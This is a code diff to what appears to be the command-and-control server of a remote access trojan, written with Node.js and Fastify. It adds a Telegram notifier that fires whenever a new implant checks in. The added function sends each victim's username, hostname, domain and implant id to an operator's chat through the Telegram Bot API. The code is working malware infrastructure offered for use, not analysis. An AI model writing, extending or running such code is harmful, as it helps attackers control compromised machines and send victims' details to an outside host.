@@ -18,6 +18,19 @@ const fastify = Fastify({
 //read .env file for API_KEY entry
 const API_KEY = process.env.API_KEY
 const SOCKET_KEY = process.env.SOCKET_KEY
+const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN
+const TELEGRAM_CHAT_ID   = process.env.TELEGRAM_CHAT_ID
+
+async function telegram_notify(text) {
+  if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return
+  try {
+    await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text, parse_mode: 'Markdown' }),
+    })
+  } catch (_) {}
+}
 
 //authentication hook
 fastify.addHook('preHandler', (req, reply, done) => {
@@ -702,6 +715,7 @@ fastify.route({
       let last_seen = first_seen
       new_rat.run({ rat_id, imp_id, domain, host, user, first_seen, last_seen })
       log_event('RAT_NEW', `New implant: ${user}@${host} (${domain})`, rat_id, imp_id, { imp_id, host, user, domain })
+      telegram_notify(`🌑 *New rat checked in*\n\`${user}@${host}\` (${domain})\nImp: \`${imp_id}\``)
       //emit new_rat event
       fastify.io.emit('new_rat', { id: rat_id, imp_id: imp_id, domain: domain, host: host, user: user, first_seen: first_seen, last_seen: last_seen })
       reply.type('text/plain').send('')
